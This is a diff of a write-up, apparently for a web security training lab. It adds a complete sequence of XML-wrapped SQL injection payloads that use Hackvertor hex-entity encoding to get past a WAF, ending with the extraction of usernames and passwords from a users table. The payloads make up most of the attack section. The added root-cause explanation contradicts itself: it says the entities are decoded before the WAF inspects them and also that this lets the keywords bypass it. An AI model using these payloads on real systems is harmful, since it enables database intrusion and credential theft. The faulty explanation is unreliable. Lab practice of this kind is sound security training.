-Accept: */*
-Accept-Language: en-US,en;q=0.9
-```
-
-The payload uses XML hex entities to encode SQL keywords that would otherwise be blocked by the WAF.
-
-Column count determination:
+**Payloads:**
 
 ```xml
--- ORDER BY 1 returns 200 OK
--- ORDER BY 2 returns error
+<!-- Column count -->
+<!-- ORDER BY 1 → 200 OK -->
+<!-- ORDER BY 2 → error → 1 column -->
+<stockcheck>
+<productid><hex_entities>1 ORDER BY 1--</hex_entities></productid>
+<storeid>1</storeid>
+</stockcheck>
+
+<!-- UNION SELECT -->
+<!-- UNION SELECT NULL → 200 OK -->
+<stockcheck>
+<productid><hex_entities>1 UNION SELECT NULL--</hex_entities></productid>
+<storeid>1</storeid>
+</stockcheck>
+
+<!-- Table enumeration -->
+<!-- UNION SELECT table_name FROM information_schema.tables -->
+<stockcheck>
+<productid><hex_entities>1 UNION SELECT table_name FROM information_schema.tables--</hex_entities></productid>
+<storeid>1</storeid>
+</stockcheck>
+
+<!-- Column enumeration -->
+<!-- UNION SELECT column_name FROM information_schema.columns WHERE table_name='users' -->
+<stockcheck>
+<productid><hex_entities>1 UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--</hex_entities></productid>
+<storeid>1</storeid>
+</stockcheck>
+
+<!-- Extract credentials -->
+<!-- UNION SELECT username || '~' || password FROM users -->
+<stockcheck>
+<productid><hex_entities>1 UNION SELECT username || '~' || password FROM users--</hex_entities></productid>
+<storeid>1</storeid>
+</stockcheck>
 ```
 
-1 column. UNION SELECT:
+Tag `<hex_entities>...</hex_entities>` (Burp Hackvertor) encodes **every character** inside it into XML hex entities (`&#xHH;`) before the request is sent. The XML parser then decodes the entities before the WAF inspects them, so SQL keywords like `SELECT`, `NULL`, `FROM`, `WHERE`, and table/column names bypass the filter.
 
-```xml
--- UNION SELECT NULL returns 200 OK
-```
-
-Table enumeration via `information_schema.tables`, column enumeration of the `users` table, then extracting usernames and passwords.
-
-Log in as administrator with the extracted credentials.
+Root cause: XML parser decodes hex entities before WAF inspection, bypassing SQL keyword filters.
 
 </details>
